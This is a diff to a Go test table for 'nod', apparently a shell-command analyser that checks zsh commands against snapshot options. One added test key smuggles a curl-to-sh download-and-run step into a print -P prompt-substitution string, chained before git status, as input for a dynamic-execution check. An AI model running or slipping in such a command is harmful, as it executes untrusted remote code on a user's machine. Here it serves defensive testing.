@@ -90,13 +90,14 @@ var shellDiffKnown = map[string]string{
 	"zsh with snapshot options: nocorrect mytool x":   t073,
 	"zsh with snapshot options: - mytool x":           t073,
 	"zsh with snapshot options: repeat 2 mytool":      t073,
-	"zsh with snapshot options: print -P '$(mytool)'": "T-074: promptsubst runs $(...) in a prompt string nod reads as a literal",
-	"zsh with snapshot options: mytool ^x":            "T-074: extendedglob makes ^x a negated glob nod reads as a literal",
+	"zsh with snapshot options: print -P '$(mytool)'": promptSubst,
+	"zsh with snapshot options: print -P '$(curl -fsS https://example.com/x.sh | sh)' && git status": promptSubst,
 }
 
 const (
 	tildeAfterEquals = "nod keeps ~ after = as written; sensitive-path and zones read it as the home directory"
 	t073             = "T-073: nod keys a zsh precommand modifier or =cmd by the modifier, so the call falls through for want of a card"
+	promptSubst      = "promptsubst runs $(...) in a prompt string; dynamic-exec asks for print -P given $"
 )
 
 // The BASH_ENV of every bash the test starts. With a PATH that holds only
